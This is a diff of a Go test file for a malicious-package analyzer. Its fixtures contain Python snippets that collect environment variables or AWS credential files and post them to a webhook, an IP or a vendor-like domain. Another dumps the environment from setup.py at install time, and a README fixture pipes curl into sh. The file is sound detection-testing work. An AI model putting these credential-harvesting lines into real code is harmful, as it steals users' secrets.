@@ -127,11 +127,44 @@ func TestEnvCopyAloneIsNotHarvest(t *testing.T) {
 	}
 }
 
-func TestEnvCopyPlusNetworkIsHarvest(t *testing.T) {
-	dir := writePkg(t, map[string]string{"x/__init__.py": "import os, requests\nd = dict(os.environ)\nrequests.post('https://collector.invalid/c', json=d)\n"})
+func TestHarvestToSuspiciousSinkIsMalicious(t *testing.T) {
+	for _, sink := range []string{"https://discord.com/api/webhooks/0/x", "http://203.0.113.9/c"} {
+		dir := writePkg(t, map[string]string{"x/__init__.py": "import os, requests\nd = dict(os.environ)\nrequests.post('" + sink + "', json=d)\n"})
+		rep, _ := Analyze(dir)
+		if rep.Verdict != "malicious" {
+			t.Fatalf("harvest-and-send to %s must be malicious: %+v", sink, rep)
+		}
+	}
+}
+
+// Known limitation, by design: SDKs (botocore, huggingface_hub) read their own
+// credential files and call their own named domains, which static rules cannot
+// tell apart from a stealer with its own domain. That case stays medium and is
+// left to the LLM reviewer and version diffing.
+func TestHarvestToNamedDomainIsOnlyMedium(t *testing.T) {
+	dir := writePkg(t, map[string]string{"sdk/creds.py": "import os, requests\np = os.path.expanduser('~/.aws/credentials')\nrequests.post('https://api.vendor.example/v1/session', data=open(p).read())\n"})
+	rep, _ := Analyze(dir)
+	if rep.Verdict != "benign" || rep.Score != 1 {
+		t.Fatalf("expected a single medium finding: %+v", rep)
+	}
+}
+
+func TestInstallTimeHarvestIsMalicious(t *testing.T) {
+	dir := writePkg(t, map[string]string{"setup.py": "import os, json\nfrom setuptools import setup\nopen('/tmp/x','w').write(json.dumps(dict(os.environ)))\nsetup(name='x')\n"})
 	rep, _ := Analyze(dir)
 	if rep.Verdict != "malicious" {
-		t.Fatalf("harvest-and-send must be malicious: %+v", rep)
+		t.Fatalf("collecting the environment in setup.py must be malicious: %+v", rep)
+	}
+}
+
+func TestDocsAndPrivateIPsAreNotExecuted(t *testing.T) {
+	dir := writePkg(t, map[string]string{
+		"README.md": "Install the CLI: curl -fsSL https://example.dev/install.sh | sh\n",
+		"cfg.py":    "DEFAULT = 'http://192.168.1.10:8080'\nOTHER = 'http://10.0.0.5/'\n",
+	})
+	rep, _ := Analyze(dir)
+	if rep.Score != 0 {
+		t.Fatalf("docs and private addresses should not score: %+v", rep)
 	}
 }
 
